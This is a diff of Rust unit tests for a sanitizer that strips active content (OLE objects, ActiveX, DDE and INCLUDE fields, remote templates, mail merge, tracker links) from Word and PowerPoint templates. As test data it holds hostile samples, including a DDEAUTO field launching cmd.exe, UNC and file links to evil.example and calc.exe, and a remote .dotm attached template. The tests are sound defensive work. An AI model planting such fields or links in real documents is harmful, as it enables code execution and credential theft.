-        let kept = super::part(&template, LAYOUT, &|_| false).unwrap();
+        let kept = super::part(&template, LAYOUT, &|_| false, &|_| false).unwrap();
         assert_eq!(ids(&kept), ["rId1", "rId2", "rId3", "rId4"]);
     }
 
@@ -892,7 +1522,10 @@ mod tests {
                 r#"<Relationship Id="rId1" Type="{R}/slideMaster" Target="../slideMasters/slideMaster1.xml"/><Relationship Id="rId2" Type="{R}/slide" Target="../slides/slide1.xml"/><Relationship Id="rId2" Type="{R}/hyperlink" Target="https://tracker.example/a.png" TargetMode="External"/>"#
             ),
         );
-        let part = super::part(&template, LAYOUT, &|r| r.kind.ends_with("/slide")).unwrap();
+        let part = super::part(&template, LAYOUT, &|r| r.kind.ends_with("/slide"), &|_| {
+            false
+        })
+        .unwrap();
         assert_eq!(ids(&part), ["rId1"]);
         assert_eq!(
             part.removed,
@@ -916,7 +1549,8 @@ mod tests {
             format!(r#"<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="{R}/slide" Target="../slides/slide1.xml"/><Relationship Id="rId2" Type="{R}/image" Target="a.png"/></Relationships>"#).into_bytes(),
         ));
         let template = Template::read(&crate::zip::write(&entries)).unwrap();
-        let part = super::part(&template, data, &|r| r.kind.ends_with("/slide")).unwrap();
+        let part =
+            super::part(&template, data, &|r| r.kind.ends_with("/slide"), &|_| false).unwrap();
         assert_eq!(ids(&part), ["rId2"]);
         assert!(part.xml.is_none() && part.removed.is_empty());
         assert!(!text(&part.rels).contains("slide1"));
@@ -1077,11 +1711,11 @@ mod tests {
             ],
         );
         let part = part(&template, LAYOUT).unwrap();
+        // An attached template is reported as one, whatever its target (C70).
         assert_eq!(
             part.removed,
             [
-                Removed::External {
-                    kind: "attachedTemplate".into(),
+                Removed::AttachedTemplate {
                     target: "https://example.com/t.dotx".into()
                 },
                 Removed::ActiveX,
@@ -1590,5 +2224,664 @@ mod tests {
         assert!(!looks_like_xml(b"\x3C\x00\x01\x00\x00\xD8\x41\x00"));
         assert!(!looks_like_xml(b"\x00\x3C\x00\x02LP"));
         assert!(!looks_like_xml(b"\xFF\xFE\x20\x00<\x00\x00\xDC"));
+    }
+
+    // docx (§10.4, C70).
+
+    const WORD: &str = r#"xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships" xmlns:v="urn:schemas-microsoft-com:vml" xmlns:o="urn:schemas-microsoft-com:office:office" xmlns:mc="http://schemas.openxmlformats.org/markup-compatibility/2006" xmlns:wp="http://schemas.openxmlformats.org/drawingml/2006/wordprocessingDrawing" xmlns:a="http://schemas.openxmlformats.org/drawingml/2006/main""#;
+    const HEADER: &str = "word/header1.xml";
+
+    /// A docx package whose header is `xml` with `rels`, as `template` writes a deck's layout.
+    fn word(xml: &str, rels: &[(&str, &str, &str, bool)]) -> Template {
+        let relationships: String = rels
+            .iter()
+            .map(|(id, kind, target, external)| {
+                let mode = if *external {
+                    r#" TargetMode="External""#
+                } else {
+                    ""
+                };
+                format!(r#"<Relationship Id="{id}" Type="{R}/{kind}" Target="{target}"{mode}/>"#)
+            })
+            .collect();
+        let entries: Vec<(String, Vec<u8>)> = [
+            ("[Content_Types].xml", r#"<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.template.main+xml"/></Types>"#.as_bytes().to_vec()),
+            ("_rels/.rels", format!(r#"<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="{R}/officeDocument" Target="word/document.xml"/></Relationships>"#).into_bytes()),
+            ("word/document.xml", format!("<w:document {WORD}><w:body/></w:document>").into_bytes()),
+            (HEADER, xml.as_bytes().to_vec()),
+            ("word/_rels/header1.xml.rels", format!(r#"<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">{relationships}</Relationships>"#).into_bytes()),
+        ]
+        .into_iter()
+        .map(|(name, data)| (name.to_string(), data))
+        .collect();
+        Template::read(&crate::zip::write(&entries)).unwrap()
+    }
+
+    fn header(body: &str) -> String {
+        format!("<w:hdr {WORD}>{body}</w:hdr>")
+    }
+
+    /// A complex field: its instruction, and its result if it has one.
+    fn field(instruction: &str, result: Option<&str>) -> String {
+        let result = result.map_or(String::new(), |r| {
+            format!(r#"<w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>{r}</w:t></w:r>"#)
+        });
+        format!(
+            r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve">{instruction}</w:instrText></w:r>{result}<w:r><w:fldChar w:fldCharType="end"/></w:r>"#
+        )
+    }
+
+    fn sanitized(xml: &str) -> Part {
+        part(&word(&header(xml), &[]), HEADER).unwrap()
+    }
+
+    fn fields_of(removed: &[Removed]) -> Vec<&str> {
+        removed
+            .iter()
+            .map(|r| match r {
+                Removed::Field { kind } => kind.as_str(),
+                other => panic!("not a field: {other:?}"),
+            })
+            .collect()
+    }
+
+    #[test]
+    fn the_allowed_field_types_are_sorted_and_read_without_case() {
+        assert!(FIELDS.is_sorted());
+        assert_eq!(field_type("  page \\* MERGEFORMAT"), "page");
+        assert_eq!(field_type("=2+2"), "=");
+        assert_eq!(field_type(r#"DDEAUTO"c:\x""#), "DDEAUTO");
+        assert_eq!(field_type(r"STYLEREF\l"), "STYLEREF");
+        assert!(allowed_field(" page "));
+        assert!(allowed_field("= SUM(ABOVE)"));
+        assert!(!allowed_field(""));
+        assert!(!allowed_field("DDE excel x"));
+        assert!(!allowed_field("PAGES"));
+    }
+
+    #[test]
+    fn a_hyperlink_field_stays_only_for_a_destination_section_4_5_allows_or_a_location() {
+        assert!(allowed_field(
+            r#" HYPERLINK "https://example.com/" \o "tip" "#
+        ));
+        assert!(allowed_field(r#" HYPERLINK \l "top" "#));
+        assert!(allowed_field(
+            r#" HYPERLINK \o "file:///x" "https://example.com/" "#
+        ));
+        assert!(!allowed_field(r#" HYPERLINK "file:///C:/calc.exe" "#));
+        assert!(!allowed_field(" HYPERLINK "));
+        assert!(!allowed_field(r#" HYPERLINK \l "#));
+        // A backslash and a backslash isn't a switch: an unquoted UNC path is a destination.
+        assert!(!allowed_field(
+            r#" HYPERLINK \l "top" \\evil.example\share "#
+        ));
+        // In quotes, `\\` stands for `\`: a UNC path.
+        assert!(!allowed_field(r#" HYPERLINK "\\\\evil.example\\share" "#));
+        assert_eq!(
+            field_arguments(r#" "\\\\a\\b" \l "x\"y" "#),
+            [
+                (r"\\a\b".to_string(), false),
+                (r"\l".to_string(), true),
+                (r#"x"y"#.to_string(), false)
+            ]
+        );
+    }
+
+    #[test]
+    fn docx_objects_and_controls_go_whole_and_their_runs_stay() {
+        let embedded = r#"<w:object><v:shape id="s1"><v:imagedata r:id="rId2"/></v:shape><o:OLEObject Type="Embed" r:id="rId1"/></w:object>"#;
+        let control = r#"<w:object><v:shape id="s2"/><w:control r:id="rId3"/></w:object>"#;
+        let pict = r#"<w:pict><v:shape id="s3"/><w:control r:id="rId3"/></w:pict>"#;
+        let shape = r#"<w:pict><v:shape id="s4"><v:imagedata r:id="rId2"/></v:shape></w:pict>"#;
+        let alternate = r#"<mc:AlternateContent><mc:Choice Requires="v"><w:object><o:OLEObject r:id="rId4"/></w:object></mc:Choice><mc:Fallback><w:object><o:OLEObject r:id="rId4"/></w:object></mc:Fallback></mc:AlternateContent>"#;
+        let xml = format!(
+            r#"<w:p><w:r><w:t>kept</w:t></w:r><w:r>{embedded}</w:r><w:r>{control}</w:r><w:r>{pict}</w:r><w:r>{shape}</w:r><w:r>{alternate}</w:r><w:r><w:control r:id="rId3"/></w:r></w:p>"#
+        );
+        let part = part(
+            &word(
+                &header(&xml),
+                &[
+                    ("rId1", "oleObject", "embeddings/oleObject1.bin", false),
+                    ("rId2", "image", "media/image1.png", false),
+                    ("rId3", "control", "activeX/activeX1.xml", false),
+                    ("rId4", "oleObject", "embeddings/oleObject2.bin", false),
+                ],
+            ),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(
+            part.removed,
+            [
+                Removed::OleObject,
+                Removed::ActiveX,
+                Removed::ActiveX,
+                Removed::OleObject,
+                Removed::ActiveX,
+            ]
+        );
+        let text = text(&part.xml);
+        assert!(!text.contains("w:object") && !text.contains("w:control"));
+        assert!(!text.contains("OLEObject"));
+        // A plain VML picture isn't an object: it and the image it shows stay.
+        assert!(text.contains(r#"<v:shape id="s4">"#));
+        assert!(text.contains("<w:r><w:t>kept</w:t></w:r><w:r></w:r>"));
+        assert_eq!(ids(&part), ["rId2"]);
+    }
+
+    #[test]
+    fn imported_content_and_sub_documents_go_with_their_relationships() {
+        let part = part(
+            &word(
+                &header(
+                    r#"<w:altChunk r:id="rId1"/><w:p><w:subDoc r:id="rId2"/></w:p><w:p><w:r><w:t>kept</w:t></w:r></w:p>"#,
+                ),
+                &[
+                    ("rId1", "aFChunk", "afchunk.htm", false),
+                    ("rId2", "subDocument", "file:///C:/chapter.docx", true),
+                    ("rId3", "aFChunk", "other.htm", false),
+                    ("rId4", "subDocument", "chapter.docx", false),
+                ],
+            ),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(
+            part.removed,
+            [
+                Removed::Imported,
+                Removed::SubDocument,
+                Removed::Imported,
+                Removed::SubDocument
+            ]
+        );
+        assert!(ids(&part).is_empty());
+        assert!(
+            text(&part.xml).ends_with("><w:p></w:p><w:p><w:r><w:t>kept</w:t></w:r></w:p></w:hdr>")
+        );
+    }
+
+    #[test]
+    fn allowed_fields_leave_the_part_as_it_is() {
+        let nested = format!(
+            r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText>IF </w:instrText></w:r>{}<w:r><w:instrText> = 1 "a" "b"</w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>a</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#,
+            field(" PAGE ", Some("1"))
+        );
+        let xml = format!(
+            r#"<w:p>{}<w:fldSimple w:instr=" NUMPAGES "><w:r><w:t>3</w:t></w:r></w:fldSimple>{}{}{}{nested}</w:p>"#,
+            field(" PAGE ", Some("1")),
+            field(r#" HYPERLINK "https://example.com/" "#, Some("Site")),
+            field(r#" HYPERLINK \l "top" "#, None),
+            field("=2+2", Some("4")),
+        );
+        let part = sanitized(&xml);
+        assert!(part.removed.is_empty());
+        assert!(part.xml.is_none());
+    }
+
+    #[test]
+    fn a_refused_field_keeps_its_result_as_text() {
+        let xml = format!(
+            r#"<w:p><w:r><w:t>Before </w:t></w:r>{}<w:r><w:t> after</w:t></w:r></w:p>"#,
+            field(
+                r#" DDEAUTO c:\\windows\\system32\\cmd.exe "/k calc" "#,
+                Some("Quarterly")
+            )
+        );
+        let part = sanitized(&xml);
+        assert_eq!(fields_of(&part.removed), ["DDEAUTO"]);
+        let text = text(&part.xml);
+        // The runs that held the field characters stay, empty; the instruction's run goes.
+        assert!(text.contains("<w:r><w:t>Before </w:t></w:r><w:r></w:r><w:r></w:r><w:r><w:t>Quarterly</w:t></w:r><w:r></w:r><w:r><w:t> after</w:t></w:r>"), "{text}");
+        assert!(!text.contains("instrText") && !text.contains("fldChar"));
+    }
+
+    #[test]
+    fn a_refused_simple_field_is_replaced_by_its_content() {
+        let part = sanitized(
+            r#"<w:p><w:fldSimple w:instr=" INCLUDETEXT &quot;\\evil\x.docx&quot; "><w:r><w:t>Included</w:t></w:r></w:fldSimple><w:fldSimple w:instr="ASK x"/></w:p>"#,
+        );
+        assert_eq!(fields_of(&part.removed), ["INCLUDETEXT", "ASK"]);
+        assert!(text(&part.xml).ends_with("><w:p><w:r><w:t>Included</w:t></w:r></w:p></w:hdr>"));
+    }
+
+    #[test]
+    fn a_field_without_a_result_goes_whole() {
+        let part = sanitized(&format!(
+            r#"<w:p>{}<w:r><w:t>kept</w:t></w:r></w:p>"#,
+            field(
+                r#" INCLUDEPICTURE "https://tracker.example/p.png" \d "#,
+                None
+            )
+        ));
+        assert_eq!(fields_of(&part.removed), ["INCLUDEPICTURE"]);
+        assert!(
+            text(&part.xml)
+                .ends_with("><w:p><w:r></w:r><w:r></w:r><w:r><w:t>kept</w:t></w:r></w:p></w:hdr>")
+        );
+    }
+
+    #[test]
+    fn a_computed_type_and_a_field_holding_a_refused_one_are_refused_once() {
+        let quote = field(r#"QUOTE "DDEAUTO""#, Some("DDEAUTO"));
+        let computed = format!(
+            r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r>{quote}<w:r><w:instrText> c:\x.exe</w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>Computed</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#
+        );
+        let holding = format!(
+            r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText>IF 1 = 1 "</w:instrText></w:r>{}<w:r><w:instrText>" ""</w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>Holding</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#,
+            field("DDE excel x", Some("inner"))
+        );
+        let part = sanitized(&format!("<w:p>{computed}</w:p><w:p>{holding}</w:p>"));
+        assert_eq!(fields_of(&part.removed), ["", "IF"]);
+        let text = text(&part.xml);
+        assert!(!text.contains("DDE") && !text.contains("inner"), "{text}");
+        assert!(text.contains("<w:t>Computed</w:t>") && text.contains("<w:t>Holding</w:t>"));
+    }
+
+    #[test]
+    fn a_field_type_is_read_however_it_is_written() {
+        let split = r#"<w:r><w:fldChar w:fldCharType="begin"/><w:instrText xml:space="preserve"> dde</w:instrText></w:r><w:r><w:instrText>&#97;<![CDATA[ut]]>o c:\x.exe</w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>Split</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#;
+        let deleted = r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:delInstrText>LINK x</w:delInstrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#;
+        let part = sanitized(&format!("<w:p>{split}</w:p><w:p>{deleted}</w:p>"));
+        assert_eq!(fields_of(&part.removed), ["ddeauto", "LINK"]);
+        let text = text(&part.xml);
+        // The begin's own run loses the begin and the instruction after it.
+        assert!(text.contains("<w:p><w:r></w:r><w:r></w:r><w:r><w:t>Split</w:t></w:r><w:r></w:r></w:p><w:p><w:r></w:r><w:r></w:r></w:p>"), "{text}");
+    }
+
+    #[test]
+    fn a_text_box_is_a_story_of_its_own() {
+        let boxed = format!(
+            r#"<w:pict><v:shape id="b"><v:textbox><w:txbxContent><w:p>{}</w:p></w:txbxContent></v:textbox></v:shape></w:pict>"#,
+            field(" DDEAUTO cmd ", Some("Boxed"))
+        );
+        let xml = format!(
+            r#"<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText> PAGE </w:instrText></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r>{boxed}</w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>"#
+        );
+        let part = sanitized(&xml);
+        assert_eq!(fields_of(&part.removed), ["DDEAUTO"]);
+        let text = text(&part.xml);
+        assert_eq!(text.matches("<w:fldChar ").count(), 3, "{text}");
+        assert!(text.contains("<w:t>Boxed</w:t>") && text.contains(" PAGE "));
+    }
+
+    #[test]
+    fn unbalanced_fields_make_the_part_invalid() {
+        let end = r#"<w:p><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>"#;
+        let open = r#"<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r></w:p>"#;
+        let twice = format!(
+            r#"<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:fldChar w:fldCharType="separate"/></w:r>{}</w:p>"#,
+            r#"<w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#
+        );
+        // A text box's field can't close one its part opened.
+        let across = r#"<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:pict><v:shape><v:textbox><w:txbxContent><w:p><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p></w:txbxContent></v:textbox></v:shape></w:pict></w:r></w:p>"#;
+        for xml in [end, open, &twice, across] {
+            let error = part(&word(&header(xml), &[]), HEADER).unwrap_err();
+            assert!(
+                error.0.contains("field characters that don't balance"),
+                "{}",
+                error.0
+            );
+        }
+    }
+
+    #[test]
+    fn a_fields_dirty_flag_goes_unreported() {
+        let part = sanitized(
+            r#"<w:p><w:r><w:fldChar w:fldCharType="begin" w:dirty="true"/></w:r><w:r><w:instrText> PAGE </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r><w:fldSimple w:instr="NUMPAGES" w:dirty="1"><w:r><w:t>3</w:t></w:r></w:fldSimple></w:p>"#,
+        );
+        assert!(part.removed.is_empty());
+        let text = text(&part.xml);
+        assert!(!text.contains("dirty"));
+        assert!(text.contains(r#"<w:fldChar w:fldCharType="begin"/>"#));
+        assert!(text.contains(r#"<w:fldSimple w:instr="NUMPAGES">"#));
+    }
+
+    #[test]
+    fn a_word_hyperlink_loses_a_refused_destination_and_keeps_its_runs() {
+        let part = part(
+            &word(
+                &header(
+                    r#"<w:p><w:hyperlink r:id="rId1"><w:r><w:t>Site</w:t></w:r></w:hyperlink><w:hyperlink r:id="rId2" w:history="1"><w:r><w:t>Help</w:t></w:r></w:hyperlink><w:r><w:pict><v:shape><v:imagedata r:id="rId3"/></v:shape></w:pict></w:r></w:p>"#,
+                ),
+                &[
+                    ("rId1", "hyperlink", "https://example.com/", true),
+                    ("rId2", "hyperlink", "file:///C:/calc.exe", true),
+                    ("rId3", "hyperlink", "https://tracker.example/x.png", true),
+                ],
+            ),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(
+            part.removed,
+            [
+                Removed::Hyperlink {
+                    target: "file:///C:/calc.exe".into()
+                },
+                Removed::Misused {
+                    target: "https://tracker.example/x.png".into()
+                },
+            ]
+        );
+        let text = text(&part.xml);
+        assert!(
+            text.contains(r#"<w:hyperlink r:id="rId1"><w:r><w:t>Site</w:t></w:r></w:hyperlink>"#)
+        );
+        assert!(
+            text.contains(r#"<w:hyperlink w:history="1"><w:r><w:t>Help</w:t></w:r></w:hyperlink>"#)
+        );
+        assert!(text.contains("<v:imagedata/>"));
+        assert_eq!(ids(&part), ["rId1"]);
+    }
+
+    #[test]
+    fn vml_keeps_embedded_images_and_loses_locations() {
+        let part = part(
+            &word(
+                &header(
+                    r#"<w:p><w:r><w:pict><v:shape id="a" href="file://evil.example/x"><v:imagedata r:id="rId1" r:href="rId2" o:title=""/></v:shape><v:shape id="b" href="https://example.com/"><v:fill r:id="rId3" type="frame"/></v:shape><v:shape id="c"><v:imagedata src="http://tracker.example/s.png"/></v:shape><v:shape id="d"><v:imagedata r:id="rId1" o:href="file:///C:/logo.png"/></v:shape></w:pict></w:r></w:p>"#,
+                ),
+                &[
+                    ("rId1", "image", "media/logo.png", false),
+                    ("rId2", "image", "https://tracker.example/logo.png", true),
+                    ("rId3", "image", "https://tracker.example/fill.png", true),
+                ],
+            ),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(
+            part.removed,
+            [
+                Removed::Hyperlink {
+                    target: "file://evil.example/x".into()
+                },
+                Removed::LinkedImage {
+                    target: "http://tracker.example/s.png".into()
+                },
+                Removed::LinkedImage {
+                    target: "file:///C:/logo.png".into()
+                },
+                Removed::External {
+                    kind: "image".into(),
+                    target: "https://tracker.example/logo.png".into()
+                },
+                Removed::External {
+                    kind: "image".into(),
+                    target: "https://tracker.example/fill.png".into()
+                },
+            ]
+        );
+        let text = text(&part.xml);
+        assert!(
+            text.contains(r#"<v:shape id="a"><v:imagedata r:id="rId1" o:title=""/>"#),
+            "{text}"
+        );
+        assert!(
+            text.contains(r#"<v:shape id="b" href="https://example.com/"><v:fill type="frame"/>"#)
+        );
+        assert!(text.contains(r#"<v:shape id="c"><v:imagedata/>"#));
+        assert!(text.contains(r#"<v:shape id="d"><v:imagedata r:id="rId1"/>"#));
+        assert_eq!(ids(&part), ["rId1"]);
+    }
+
+    #[test]
+    fn settings_lose_an_attached_template_mail_merge_and_updating_on_open() {
+        let settings = format!(
+            r#"<w:settings {WORD}><w:attachedTemplate r:id="rId1"/><w:linkStyles/><w:mailMerge><w:connectString w:val="Data Source=\\evil\db"/><w:query w:val="SELECT 1"/><w:dataSource r:id="rId2"/></w:mailMerge><w:defaultTabStop w:val="720"/><w:updateFields w:val="true"/></w:settings>"#
+        );
+        let part = part(
+            &word(
+                &settings,
+                &[
+                    (
+                        "rId1",
+                        "attachedTemplate",
+                        "https://evil.example/t.dotm",
+                        true,
+                    ),
+                    (
+                        "rId2",
+                        "mailMergeSource",
+                        "file://evil.example/db.accdb",
+                        true,
+                    ),
+                ],
+            ),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(
+            part.removed,
+            [
+                Removed::AttachedTemplate {
+                    target: "https://evil.example/t.dotm".into()
+                },
+                Removed::MailMerge,
+            ]
+        );
+        assert!(ids(&part).is_empty());
+        assert!(text(&part.xml).ends_with(r#"><w:defaultTabStop w:val="720"/></w:settings>"#));
+    }
+
+    #[test]
+    fn a_docx_graphics_payload_takes_its_drawing() {
+        let part = part(
+            &word(
+                &header(
+                    r#"<w:p><w:r><w:drawing><wp:inline><a:graphic><a:graphicData uri="x"><c:chart xmlns:c="http://schemas.openxmlformats.org/drawingml/2006/chart" r:id="rId1"/></a:graphicData></a:graphic></wp:inline></w:drawing><w:t>kept</w:t></w:r></w:p>"#,
+                ),
+                &[("rId1", "chart", "https://evil.example/chart.xml", true)],
+            ),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(part.removed.len(), 1);
+        assert!(text(&part.xml).ends_with("><w:p><w:r><w:t>kept</w:t></w:r></w:p></w:hdr>"));
+    }
+
+    #[test]
+    fn released_relationships_go_unreported_whatever_their_type() {
+        let template = word(
+            &header("<w:p/>"),
+            &[
+                ("rId1", "oleObject", "file:///C:/budget.xlsx", true),
+                ("rId2", "image", "https://tracker.example/x.png", true),
+                ("rId3", "hyperlink", "file:///C:/calc.exe", true),
+                ("rId4", "image", "https://tracker.example/kept.png", true),
+            ],
+        );
+        let part = super::part(&template, HEADER, &|_| false, &|r| r.id != "rId4").unwrap();
+        assert_eq!(
+            part.removed,
+            [Removed::External {
+                kind: "image".into(),
+                target: "https://tracker.example/kept.png".into()
+            }]
+        );
+        assert!(ids(&part).is_empty());
+    }
+
+    #[test]
+    fn strict_word_parts_are_read_like_transitional_ones() {
+        let xml = r#"<w:hdr xmlns:w="http://purl.oclc.org/ooxml/wordprocessingml/main" xmlns:r="http://purl.oclc.org/ooxml/officeDocument/relationships"><w:p><w:r><w:object><w:objectEmbed r:id="rId1"/></w:object></w:r><w:fldSimple w:instr="DDEAUTO cmd"><w:r><w:t>Strict</w:t></w:r></w:fldSimple></w:p></w:hdr>"#;
+        let part = part(
+            &word(xml, &[("rId1", "oleObject", "embeddings/o.bin", false)]),
+            HEADER,
+        )
+        .unwrap();
+        assert_eq!(
+            part.removed,
+            [
+                Removed::OleObject,
+                Removed::Field {
+                    kind: "DDEAUTO".into()
+                }
+            ]
+        );
+        assert!(
+            text(&part.xml)
+                .ends_with("><w:p><w:r></w:r><w:r><w:t>Strict</w:t></w:r></w:p></w:hdr>")
+        );
+        assert!(ids(&part).is_empty());
+    }
+
+    #[test]
+    fn the_generated_docx_template_loses_each_kind_of_active_content() {
+        let template = Template::read(include_bytes!(
+            "../../../spec/conformance/templates/docx-active-content.dotx"
+        ))
+        .unwrap();
+        let field = |kind: &str| Removed::Field { kind: kind.into() };
+        let cases: [(&str, Vec<Removed>, Vec<&str>); 9] = [
+            (
+                "word/header1.xml",
+                vec![
+                    Removed::OleObject,
+                    Removed::OleObject,
+                    Removed::ActiveX,
+                    Removed::ActiveX,
+                    Removed::OleObject,
+                    Removed::Imported,
+                    Removed::SubDocument,
+                ],
+                vec![],
+            ),
+            (
+                "word/header2.xml",
+                vec![
+                    field("DDEAUTO"),
+                    field("INCLUDETEXT"),
+                    field("INCLUDEPICTURE"),
+                    field("HYPERLINK"),
+                    field("dde\u{61}uto"),
+                    field(""),
+                    field("IF"),
+                ],
+                vec![],
+            ),
+            ("word/header3.xml", vec![field("DDEAUTO")], vec![]),
+            (
+                "word/header4.xml",
+                vec![Removed::OleObject, field("DDEAUTO")],
+                vec![],
+            ),
+            (
+                "word/footer1.xml",
+                vec![
+                    Removed::Hyperlink {
+                        target: "file://evil.example/share/x".into(),
+                    },
+                    Removed::LinkedImage {
+                        target: "http://tracker.example/src.png".into(),
+                    },
+                    Removed::LinkedImage {
+                        target: "file:///C:/Pictures/logo.png".into(),
+                    },
+                    Removed::Hyperlink {
+                        target: "file:///C:/Windows/System32/calc.exe".into(),
+                    },
+                    Removed::External {
+                        kind: "image".into(),
+                        target: "https://tracker.example/logo.png".into(),
+                    },
+                    Removed::External {
+                        kind: "image".into(),
+                        target: "https://tracker.example/fill.png".into(),
+                    },
+                ],
+                vec!["rId1", "rId3"],
+            ),
+            ("word/footer2.xml", vec![], vec!["rId1"]),
+            (
+                "word/settings.xml",
+                vec![
+                    Removed::AttachedTemplate {
+                        target: "https://evil.example/templates/brand.dotm".into(),
+                    },
+                    Removed::MailMerge,
+                ],
+                vec![],
+            ),
+            (
+                "word/webSettings.xml",
+                vec![Removed::External {
+                    kind: "frame".into(),
+                    target: "https://evil.example/frame.htm".into(),
+                }],
+                vec![],
+            ),
+            ("word/footnotes.xml", vec![], vec![]),
+        ];
+        for (name, removed, kept) in cases {
+            let part = part(&template, name).unwrap();
+            assert_eq!(part.removed, removed, "{name}");
+            assert_eq!(ids(&part), kept, "{name}");
+            if removed.is_empty() {
+                assert!(
+                    part.xml.is_none() && part.rels.is_none(),
+                    "{name} is rewritten"
+                );
+                continue;
+            }
+            // What stays is well-formed and holds none of what went.
+            let text = text(&part.xml);
+            crate::dom::parse(text.as_bytes()).unwrap();
+            for gone in [
+                "w:object",
+                "w:control",
+                "OLEObject",
+                "objectEmbed",
+                "altChunk",
+                "subDoc",
+                "DDE",
+                "INCLUDE",
+                "dirty",
+                "attachedTemplate",
+                "linkStyles",
+                "mailMerge",
+                "connectString",
+                "updateFields",
+                "sourceFileName",
+                "src=",
+                "o:href",
+                "file:",
+            ] {
+                assert!(!text.contains(gone), "{name} keeps {gone}: {text}");
+            }
+        }
+        // Each refused field's result stays as text, and the fields that stay are whole.
+        let text = text(&part(&template, "word/header2.xml").unwrap().xml);
+        for result in [
+            "Quarterly",
+            "Included",
+            "Help",
+            "Split",
+            "Computed",
+            "Holding",
+            "Title",
+            "2026",
+        ] {
+            assert!(text.contains(&format!("<w:t>{result}</w:t>")), "{result}");
+        }
+        assert!(text.contains(" PAGE ") && text.contains("NUMPAGES") && text.contains("STYLEREF"));
+        assert!(text.contains(r#"HYPERLINK "https://example.com/""#));
+    }
+
+    #[test]
+    fn the_generated_unbalanced_fields_are_invalid() {
+        let template = Template::read(include_bytes!(
+            "../../../spec/conformance/templates/docx-unbalanced-fields.dotx"
+        ))
+        .unwrap();
+        for name in ["word/header1.xml", "word/header2.xml", "word/header3.xml"] {
+            let error = part(&template, name).unwrap_err();
+            assert!(
+                error.0.contains("don't balance") && error.0.contains(name),
+                "{}",
+                error.0
+            );
+        }
     }
 }
